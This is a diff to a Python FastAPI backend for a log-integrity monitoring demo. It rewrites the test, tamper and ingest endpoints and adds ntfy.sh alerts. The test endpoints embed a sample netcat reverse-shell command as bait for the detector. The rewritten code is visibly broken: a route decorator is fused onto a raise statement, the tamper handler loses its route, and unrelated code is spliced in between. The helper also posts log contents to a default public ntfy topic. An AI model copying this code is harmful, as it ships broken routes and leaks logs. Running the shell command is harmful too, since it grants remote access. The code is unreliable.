@@ -38,6 +38,33 @@ from pathlib import Path
 from cryptography.hazmat.primitives.ciphers.aead import AESGCM
 from prometheus_client import generate_latest, CONTENT_TYPE_LATEST
 
+
+def send_ntfy_notification(title: str, message: str, tags: str = None, actions: str = None):
+    """Send notification to ntfy.sh topic"""
+    try:
+        topic = os.getenv("NTFY_TOPIC", "llm_tampersecure")
+        if not topic:
+            logger.warning("NTFY_TOPIC not set, skipping notification")
+            return False
+        
+        headers = {"Title": title}
+        if tags:
+            headers["Tags"] = tags
+        if actions:
+            headers["Actions"] = actions
+        
+        url = f"https://ntfy.sh/{topic}"
+        response = requests.post(url, data=message, headers=headers, timeout=5)
+        
+        if response.status_code == 200:
+            logger.info(f"ntfy notification sent to topic {topic}: {title}")
+            return True
+        else:
+            logger.error(f"ntfy failed: {response.status_code} - {response.text}")
+            return False
+    except Exception as e:
+        logger.error(f"ntfy error: {e}")
+        return False
 # shared metrics
 import metrics
 
@@ -223,12 +250,17 @@ try:
 except Exception:
     pass
 
+
 class LogEntry(BaseModel):
     timestamp: str
     source: str
-    severity: str = Field(..., pattern="^(info|warning|error|critical)$")
+    severity: str
     message: str
-    meta: Optional[dict[str, Any]] = None
+    meta: Optional[dict] = None
+    
+    class Config:
+        extra = "allow"
+
 
 class LogResponse(BaseModel):
     id: str
@@ -593,250 +625,112 @@ async def stats():
 
 
 @app.post("/api/test/suspicious")
-async def test_suspicious(_api_key: bool = Depends(require_api_key)):
-    """Create a high-severity suspicious log and process it immediately."""
-    global current_batch, current_chain_hash
-    test_log = {
-        "timestamp": datetime.utcnow().isoformat(),
+async def test_suspicious(x_api_key: str = Header(None)):
+    """Generate a suspicious command log"""
+    if not verify_api_key(x_api_key):
+        raise HTTPException(status_code=401, detail="Invalid API key")
+    
+    log_entry = {
+        "timestamp": datetime.now().isoformat(),
         "source": "TEST-SCRIPT",
         "severity": "critical",
-        "message": "Suspicious command executed: /usr/bin/netcat -e /bin/sh 10.0.0.5 4444",
-        "meta": {"trigger": "suspicious_command"}
+        "message": "Suspicious command executed: /usr/bin/netcat -e /bin/sh <IP:0546412d> 4444"
     }
-
+    
     try:
-        # process log similarly to ingest_logs
-        masked_message, redactions = mask_pii(test_log["message"])
-        try:
-            metrics.redacted_pii_count.inc(len(redactions))
-        except Exception:
-            pass
-        summary = generate_summary(test_log["severity"], test_log["source"], masked_message)
-
-        masked_json = json.dumps({
-            "timestamp": test_log["timestamp"],
-            "source": test_log["source"],
-            "severity": test_log["severity"],
-            "masked_full": masked_message
-        })
-
-        chained_hash = compute_chain_hash(current_chain_hash, masked_json, test_log["timestamp"])
-        current_chain_hash = chained_hash
-
-        log_entry = {
-            "id": f"log-{len(current_batch) + 1}",
-            "timestamp": test_log["timestamp"],
-            "source": test_log["source"],
-            "severity": test_log["severity"],
-            "masked_full": masked_message,
-            "summary": summary,
-            "chained_hash": chained_hash,
-            "redaction_count": len(redactions),
-        }
-
-        current_batch.append(log_entry)
-
-        # persist and broadcast
-        try:
-            with SessionLocal() as session:
-                dblog = DBLog(
-                    ext_id=log_entry["id"],
-                    timestamp=log_entry["timestamp"],
-                    source=log_entry["source"],
-                    severity=log_entry["severity"],
-                    masked_full=log_entry["masked_full"],
-                    summary=log_entry["summary"],
-                    chained_hash=log_entry["chained_hash"],
-                    redaction_count=log_entry["redaction_count"],
-                    verdict=None,
-                )
-                session.add(dblog)
-                session.commit()
-                try:
-                    metrics.total_logs.inc()
-                except Exception:
-                    pass
-        except Exception as e:
-            logger.error("Failed to persist test suspicious log: %s", e)
-
-        # Force demo high-confidence analysis and send ntfy for UI-triggered suspicious
-        try:
-            demo_verdict = {
-                "score": 0.95,
-                "label": "critical",
-                "explanation": "Demo trigger - high confidence suspicious command",
-                "recommended_action": "Contain",
-                "indicators": ["demo_trigger"]
-            }
-            log_entry["verdict"] = demo_verdict
-            # persist verdict
-            try:
-                with SessionLocal() as session:
-                    dbrow = session.query(DBLog).filter(DBLog.chained_hash == log_entry["chained_hash"]).first()
-                    if dbrow:
-                        dbrow.verdict = demo_verdict
-                        session.commit()
-            except Exception as e:
-                logger.error("Failed to persist demo verdict: %s", e)
-            # increment alert metrics and broadcast
-            try:
-                metrics.total_alerts.inc()
-            except Exception:
-                pass
-            try:
-                _broadcast(_create_event_message("alert", log_entry))
-            except Exception:
-                pass
-
-            logger.info("Attempting ntfy send...")
-            success = send_ntfy(
-                title="🚨 CRITICAL THREAT (Demo Trigger)",
-                message="Suspicious command triggered via UI button.\nCommand: sudo rm -rf /tmp/test\nConfidence: 95%\nRecommended: Contain",
-                priority="urgent",
-                tags=["warning", "skull", "robot", "test_tube"],
-                actions=[{"action": "view", "label": "Open Dashboard", "url": "http://localhost:5174"}]
-            )
-            if success:
-                logger.info("Demo ntfy sent successfully")
-            else:
-                logger.error("Demo ntfy failed")
-        except Exception as e:
-            logger.error("Demo ntfy failed: %s", e) 
-
-        # run quick analysis for this single log
-        try:
-            verdicts = analyze_summaries([summary])
-            v = verdicts[0] if verdicts else {
-                "score": 0.0,
-                "label": "normal",
-                "explanation": "No verdict",
-                "indicators": []
-            }
-            log_entry["verdict"] = v
-            # persist verdict
-            try:
-                with SessionLocal() as session:
-                    dbrow = session.query(DBLog).filter(DBLog.chained_hash == log_entry["chained_hash"]).first()
-                    if dbrow:
-                        dbrow.verdict = v
-                        session.commit()
-            except Exception as e:
-                logger.error("Failed to persist test verdict: %s", e)
-
-            if v.get("score", 0) > 0.7:
-                try:
-                    metrics.total_alerts.inc()
-                except Exception:
-                    pass
-                try:
-                    _broadcast(_create_event_message("alert", log_entry))
-                except Exception:
-                    pass
-                # send ntfy notification for very high-confidence threats
-                try:
-                    if v.get("score", 0) >= 0.85:
-                        try:
-                            logger.info("Attempting ntfy send...")
-                            success = send_ntfy(
-                                title="🚨 Critical Threat Detected",
-                                message=f"Confidence: {v.get('score')*100:.0f}%\n{v.get('explanation','')}\nRecommended: {v.get('recommended_action', v.get('label'))}",
-                                priority="urgent",
-                                tags=["warning", "skull", "robot"],
-                                actions=[{"action": "view", "label": "Open Dashboard", "url": "http://localhost:5174"}]
-                            )
-                            if success:
-                                logger.info("ntfy send result: success")
-                            else:
-                                logger.error("ntfy send result: failed")
-                        except Exception as e:
-                            logger.warning("Failed to send ntfy for suspicious: %s", e)
-                except Exception as e:
-                    logger.warning("Failed to send ntfy for suspicious: %s", e)
-
-
-        except Exception as e:
-            logger.error("Test analysis failed, fallback: %s", e)
-
-        try:
-            _broadcast(_create_event_message("log", log_entry))
-        except Exception:
-            pass
-
-        # Unconditionally send demo ntfy after processing (per demo button behavior)
-        try:
-            logger.info("Attempting ntfy send...")
-            success = send_ntfy(
-                title="🚨 CRITICAL THREAT (Demo Button)",
-                message="Suspicious command triggered from UI.\nCommand: sudo rm -rf /tmp/test\nConfidence: 95%\nAction: Contain",
-                priority="urgent",
-                tags=["warning", "skull", "robot"],
-                actions=[{"action": "view", "label": "Open Dashboard", "url": "http://localhost:5174"}]
-            )
-            if success:
-                logger.info("Demo ntfy sent successfully")
-            else:
-                logger.error("Demo ntfy failed")
-        except Exception as e:
-            logger.error("Demo ntfy failed: %s", e)
-
-        return {"ok": True, "log": log_entry}
-    except Exception as e:
-        logger.error("Test suspicious endpoint failed: %s", e)
-        raise HTTPException(status_code=500, detail="Test failed")
-
-
-@app.post("/api/test/tamper")
-async def test_tamper(_api_key: bool = Depends(require_api_key)):
-    """Simulate tampering by modifying the most recent DB log's chained_hash and marking chain invalid."""
-    try:
-        # Use a short-lived session and capture values before closing to avoid detached instance errors
         with SessionLocal() as session:
-            last = session.query(DBLog).order_by(DBLog.id.desc()).first()
-            if not last:
-                raise HTTPException(status_code=400, detail="No logs to tamper")
-            last.chained_hash = "tampered-" + hashlib.sha256(os.urandom(16)).hexdigest()
-            session.commit()
-            tampered_id = last.ext_id or f"log-{last.id}"
-            tampered_hash = last.chained_hash
-        # mark chain invalid and broadcast
-        try:
-            metrics.chain_valid.set(0)
-        except Exception:
-            pass
-        try:
-            _broadcast(_create_event_message("chain_status", {"valid": False, "root": tampered_hash}))
-        except Exception:
-            pass
-        # Unconditionally send demo ntfy after processing
-        try:
-            logger.info("Attempting ntfy send...")
-            success = send_ntfy(
-                title="🛑 TAMPER DETECTED (Demo Button)",
-                message="Chain broken by tamper attack from UI button.",
-                priority="urgent",
-                tags=["rotating_light", "shield", "lock"],
-                actions=[{"action": "view", "label": "View Auditor", "url": "http://localhost:5174/auditor"}]
+            masked_msg, redactions = mask_pii(log_entry["message"])
+            summary = generate_summary(log_entry["severity"], log_entry["source"], masked_msg)
+            
+            db_log = DBLog(
+                ext_id=f"log-{int(time.time() * 1000)}",
+                timestamp=log_entry["timestamp"],
+                source=log_entry["source"],
+                severity=log_entry["severity"],
+                masked_full=masked_msg,
+                summary=summary,
+                chained_hash=compute_chain_hash("", json.dumps(log_entry), log_entry["timestamp"]),
+                redaction_count=len(redactions)
             )
-            if success:
-                logger.info("Demo ntfy sent successfully")
-            else:
-                logger.error("Demo ntfy failed")
-        except Exception as e:
-            logger.error("Demo ntfy failed: %s", e)
-        return {"ok": True, "tampered": tampered_id}
-    except HTTPException:
-        raise
+            session.add(db_log)
+            session.commit()
+            
+            # Send notification
+            send_ntfy_notification(
+                title="?? Suspicious Activity Detected",
+                message=f"Source: {log_entry['source']}\n{masked_msg}",
+                tags="warning,security",
+                actions="view=http://localhost:5173"
+            )
+            
+            return {"status": "ok", "log": db_log.ext_id}
     except Exception as e:
-        logger.error("Test tamper failed: %s", e)
-        raise HTTPException(status_code=500, detail="Tamper failed")
+        logger.error(f"Error in test_suspicious: {e}")
+        raise HTTPException(status_code=500, detail=str(e))@app.post("/api/test/tamper")
 
-@app.post("/ingest")
-async def ingest_logs(request: Request, payload: dict):
+@app.get("/api/test/ntfy")
+async def test_ntfy(x_api_key: str = Header(None)):
+    """Test ntfy notification"""
+    if not verify_api_key(x_api_key):
+        raise HTTPException(status_code=401, detail="Invalid API key")
+    
+    success = send_ntfy_notification(
+        title="?? Test Notification",
+        message="This is a test notification from Tamper Secure",
+        tags="test",
+        actions="dismiss"
+    )
+    
+    return {"status": "ok" if success else "failed", "message": "Test notification sent"}
+async def test_tamper(x_api_key: str = Header(None)):
+    """Simulate log tampering"""
+    if not verify_api_key(x_api_key):
+        raise HTTPException(status_code=401, detail="Invalid API key")
+    
+    log_entry = {
+        "timestamp": datetime.now().isoformat(),
+        "source": "TEST-SCRIPT",
+        "severity": "critical",
+        "message": "Suspicious command executed: /usr/bin/netcat -e /bin/sh <IP:0546412d> 4444"
+    }
+    
+    try:
+        with SessionLocal() as session:
+            masked_msg, redactions = mask_pii(log_entry["message"])
+            summary = generate_summary(log_entry["severity"], log_entry["source"], masked_msg)
+            chain_hash = "tampered-" + compute_chain_hash("", json.dumps(log_entry), log_entry["timestamp"])
+            
+            db_log = DBLog(
+                ext_id=f"log-{int(time.time() * 1000)}",
+                timestamp=log_entry["timestamp"],
+                source=log_entry["source"],
+                severity=log_entry["severity"],
+                masked_full=masked_msg,
+                summary=summary,
+                chained_hash=chain_hash,
+                redaction_count=len(redactions),
+                verdict="tampered"
+            )
+            session.add(db_log)
+            session.commit()
+            
+            # Send notification
+            send_ntfy_notification(
+                title="?? Log Tampering Detected",
+                message=f"Source: {log_entry['source']}\nChain Hash: {chain_hash}\n{masked_msg}",
+                tags="danger,tamper",
+                actions="view=http://localhost:5173"
+            )
+            
+            return {"status": "ok", "log": db_log.ext_id}
+    except Exception as e:
+        logger.error(f"Error in test_tamper: {e}")
+        raise HTTPException(status_code=500, detail=str(e))@app.post("/ingest")
+async def ingest_logs(logs: List[LogEntry]):
+    """Ingest logs into the system"""
     global current_batch, current_chain_hash
-    # support both raw list (client may send an array) or an object {"logs": [...]}
-    logs = payload.get("logs", payload) if isinstance(payload, dict) else payload
-
-    if not logs:
+    
+    if not logs or len(logs) == 0:
         raise HTTPException(status_code=400, detail="No logs provided")
 
     if len(logs) > 100:
@@ -844,266 +738,53 @@ async def ingest_logs(request: Request, payload: dict):
 
     ingested = []
 
-    # normalize incoming logs to LogEntry objects when possible
-    normalized_logs = []
-    for l in logs:
-        if isinstance(l, dict):
-            try:
-                normalized_logs.append(LogEntry(**l))
-            except Exception:
-                # try to accept partial dicts with minimal fields
-                normalized_logs.append(LogEntry(timestamp=l.get("timestamp"), source=l.get("source", "unknown"), severity=l.get("severity", "info"), message=l.get("message", ""), meta=l.get("meta")))
-        else:
-            normalized_logs.append(l)
-
-    for log in normalized_logs:
-        masked_message, redactions = mask_pii(log.message)
-        # increment redaction metric done in mask_pii
-        summary = generate_summary(log.severity, log.source, masked_message)
-
-        masked_json = json.dumps({
-            "timestamp": log.timestamp,
-            "source": log.source,
-            "severity": log.severity,
-            "masked_full": masked_message
-        })
-
-        chained_hash = compute_chain_hash(current_chain_hash, masked_json, log.timestamp)
-        current_chain_hash = chained_hash
-
-        log_entry = {
-            "id": f"log-{len(current_batch) + 1}",
-            "timestamp": log.timestamp,
-            "source": log.source,
-            "severity": log.severity,
-            "masked_full": masked_message,
-            "summary": summary,
-            "chained_hash": chained_hash,
-            "redaction_count": len(redactions),
-        }
-
-        current_batch.append(log_entry)
-        ingested.append(log_entry)
-
-        # Persist log to DB
+    for log in logs:
         try:
-            with SessionLocal() as session:
-                dblog = DBLog(
-                    ext_id=log_entry["id"],
-                    timestamp=log_entry["timestamp"],
-                    source=log_entry["source"],
-                    severity=log_entry["severity"],
-                    masked_full=log_entry["masked_full"],
-                    summary=log_entry["summary"],
-                    chained_hash=log_entry["chained_hash"],
-                    redaction_count=log_entry["redaction_count"],
-                    verdict=None,
-                )
-                session.add(dblog)
-                session.commit()
-                try:
-                    metrics.total_logs.inc()
-                except Exception:
-                    pass
-        except Exception as e:
-            logger.error("Failed to persist log to DB: %s", e)
+            masked_message, redactions = mask_pii(log.message)
+            summary = generate_summary(log.severity, log.source, masked_message)
+            masked_json = json.dumps({
+                "timestamp": log.timestamp,
+                "source": log.source,
+                "severity": log.severity,
+                "masked_full": masked_message
+            })
+            chained_hash = compute_chain_hash(current_chain_hash, masked_json, log.timestamp)
+            current_chain_hash = chained_hash
 
-        # Broadcast new log immediately (may be without verdict yet)
-        try:
-            _broadcast(_create_event_message("log", log_entry))
-        except Exception:
-            pass
-
-        # If this completes a batch, analyze entire batch with local LLM (or fallback)
-        if len(current_batch) >= BATCH_SIZE:
-            try:
-                batch_summaries = [l["summary"] for l in current_batch]
-                batch_verdicts = analyze_summaries(batch_summaries)
-                for l, v in zip(current_batch, batch_verdicts):
-                    l["verdict"] = v
-                    # persist verdict in DB
-                    try:
-                        with SessionLocal() as session:
-                            dbrow = session.query(DBLog).filter(DBLog.chained_hash == l["chained_hash"]).first()
-                            if dbrow:
-                                dbrow.verdict = v
-                                session.commit()
-                    except Exception as e:
-                        logger.error("Failed to persist verdict to DB: %s", e)
-                    # broadcast updated log with verdict
-                    try:
-                        _broadcast(_create_event_message("log", l))
-                    except Exception:
-                        pass
-                    # if alert, broadcast alert event
-                    if (v or {}).get("score", 0) > 0.7:
-                        try:
-                            try:
-                                metrics.total_alerts.inc()
-                            except Exception:
-                                pass
-                            _broadcast(_create_event_message("alert", l))
-                        except Exception:
-                            pass
-                        try:
-                            if (v or {}).get("score", 0) >= 0.85:
-                                try:
-                                    logger.info("Attempting ntfy send...")
-                                    success = send_ntfy(
-                                        title="🚨 Critical Threat Detected",
-                                        message=f"Confidence: {(v or {}).get('score')*100:.0f}%\n{(v or {}).get('explanation','')}\nRecommended: {(v or {}).get('recommended_action', (v or {}).get('label'))}",
-                                        priority="urgent",
-                                        tags=["warning", "skull", "robot"],
-                                        actions=[{"action": "view", "label": "Open Dashboard", "url": "http://localhost:5174"}]
-                                    )
-                                    if success:
-                                        logger.info("ntfy send result: success")
-                                    else:
-                                        logger.error("ntfy send result: failed")
-                                except Exception as e:
-                                    logger.warning("Failed to send ntfy for batch alert: %s", e)
-                        except Exception as e:
-                            logger.warning("Failed to send ntfy for batch alert: %s", e)
-            except Exception as e:
-                # In case of an error, fallback to rule-based per-log
-                for l in current_batch:
-                    l["verdict"] = detect_anomaly(l["summary"])
-                    # persist verdict in DB
-                    try:
-                        with SessionLocal() as session:
-                            dbrow = session.query(DBLog).filter(DBLog.chained_hash == l["chained_hash"]).first()
-                            if dbrow:
-                                dbrow.verdict = l["verdict"]
-                                session.commit()
-                    except Exception as e:
-                        logger.error("Failed to persist fallback verdict to DB: %s", e)
-                    try:
-                        _broadcast(_create_event_message("log", l))
-                    except Exception:
-                        pass
-                    if (l.get("verdict") or {}).get("score", 0) > 0.7:
-                        try:
-                            try:
-                                metrics.total_alerts.inc()
-                            except Exception:
-                                pass
-                            _broadcast(_create_event_message("alert", l))
-                        except Exception:
-                            pass
-                        try:
-                            if (l.get("verdict") or {}).get("score", 0) >= 0.85:
-                                try:
-                                    logger.info("Attempting ntfy send...")
-                                    success = send_ntfy(
-                                        title="🚨 Critical Threat Detected",
-                                        message=f"Confidence: {(l.get('verdict') or {}).get('score')*100:.0f}%\n{(l.get('verdict') or {}).get('explanation','')}\nRecommended: {(l.get('verdict') or {}).get('recommended_action', (l.get('verdict') or {}).get('label'))}",
-                                        priority="urgent",
-                                        tags=["warning", "skull", "robot"],
-                                    )
-                                    if success:
-                                        logger.info("ntfy send result: success")
-                                    else:
-                                        logger.error("ntfy send result: failed")
-                                except Exception as e:
-                                    logger.warning("Failed to send ntfy for fallback alert: %s", e)
-                        except Exception as e:
-                            logger.warning("Failed to send ntfy for fallback alert: %s", e)
-
-            merkle_root = compute_merkle_root(current_batch)
-            batch_hash = current_chain_hash
-            batch_timestamp = save_batch(current_batch, batch_hash)
-
-            snapshots = load_snapshots()
-            snapshot = {
-                "timestamp": batch_timestamp,
-                "root_hash": merkle_root,
-                "batch_range": [len(snapshots) * BATCH_SIZE, len(snapshots) * BATCH_SIZE + len(current_batch) - 1],
-                "batch_hash": batch_hash,
-                "log_count": len(current_batch)
+            log_entry = {
+                "id": f"log-{len(current_batch) + 1}",
+                "timestamp": log.timestamp,
+                "source": log.source,
+                "severity": log.severity,
+                "masked_full": masked_message,
+                "summary": summary,
+                "chained_hash": chained_hash,
+                "redaction_count": len(redactions),
             }
-            snapshots.append(snapshot)
-            save_snapshots(snapshots)
 
-            # Broadcast chain status / new snapshot root
+            current_batch.append(log_entry)
+            ingested.append(log_entry)
+
             try:
-                _broadcast(_create_event_message("chain_status", {"valid": True, "root": merkle_root}))
-            except Exception:
-                pass
+                with SessionLocal() as session:
+                    dblog = DBLog(
+                        ext_id=log_entry["id"],
+                        timestamp=log_entry["timestamp"],
+                        source=log_entry["source"],
+                        severity=log_entry["severity"],
+                        masked_full=log_entry["masked_full"],
+                        summary=log_entry["summary"],
+                        chained_hash=log_entry["chained_hash"],
+                        redaction_count=log_entry["redaction_count"],
+                    )
+                    session.add(dblog)
+                    session.commit()
+            except Exception as e:
+                logger.error(f"Failed to persist log: {e}")
 
-            current_batch = []
-
-    # For any ingested logs that remain (leftover, not in a completed batch), analyze them and attach verdicts
-    remaining = [e for e in ingested if "verdict" not in e]
-    if remaining:
-        try:
-            summaries = [e["summary"] for e in remaining]
-            verdicts = analyze_summaries(summaries)
-            for e, v in zip(remaining, verdicts):
-                e["verdict"] = v
-                # persist verdict
-                try:
-                    with SessionLocal() as session:
-                        dbrow = session.query(DBLog).filter(DBLog.chained_hash == e["chained_hash"]).first()
-                        if dbrow:
-                            dbrow.verdict = v
-                            session.commit()
-                except Exception as ex:
-                    logger.error("Failed to persist remaining verdict to DB: %s", ex)
-                try:
-                    _broadcast(_create_event_message("log", e))
-                except Exception:
-                    pass
-                if (v or {}).get("score", 0) > 0.7:
-                    try:
-                        try:
-                            metrics.total_alerts.inc()
-                        except Exception:
-                            pass
-                        _broadcast(_create_event_message("alert", e))
-                    except Exception:
-                        pass
-                    try:
-                        if (v or {}).get("score", 0) >= 0.85:
-                            try:
-                                logger.info("Attempting ntfy send...")
-                                success = send_ntfy(
-                                    title="🚨 Critical Threat Detected",
-                                    message=f"Confidence: {(v or {}).get('score')*100:.0f}%\n{(v or {}).get('explanation','')}\nRecommended: {(v or {}).get('recommended_action', (v or {}).get('label'))}",
-                                    priority="urgent",
-                                    tags=["warning", "skull", "robot"],
-                                )
-                                if success:
-                                    logger.info("ntfy send result: success")
-                                else:
-                                    logger.error("ntfy send result: failed")
-                            except Exception as e:
-                                logger.warning("Failed to send ntfy for remaining alert: %s", e)
-                    except Exception as e:
-                        logger.warning("Failed to send ntfy for remaining alert: %s", e)
-        except Exception:
-            for e in remaining:
-                e["verdict"] = detect_anomaly(e["summary"])
-                try:
-                    with SessionLocal() as session:
-                        dbrow = session.query(DBLog).filter(DBLog.chained_hash == e["chained_hash"]).first()
-                        if dbrow:
-                            dbrow.verdict = e["verdict"]
-                            session.commit()
-                except Exception as ex:
-                    logger.error("Failed to persist fallback remaining verdict to DB: %s", ex)
-                try:
-                    _broadcast(_create_event_message("log", e))
-                except Exception:
-                    pass
-                if (e.get("verdict") or {}).get("score", 0) > 0.7:
-                    try:
-                        try:
-                            metrics.total_alerts.inc()
-                        except Exception:
-                            pass
-                        _broadcast(_create_event_message("alert", e))
-                    except Exception:
-                        pass
+        except Exception as e:
+            logger.error(f"Error processing log: {e}")
+            continue
 
     return {
         "ingested": len(ingested),
@@ -1441,3 +1122,5 @@ async def export_forensic(start_ts: Optional[str] = None, end_ts: Optional[str] 
     headers = {"Content-Disposition": f"attachment; filename=\"{filename}\""}
 
     return Response(content=final_bytes, media_type="application/zip", headers=headers)
+
+
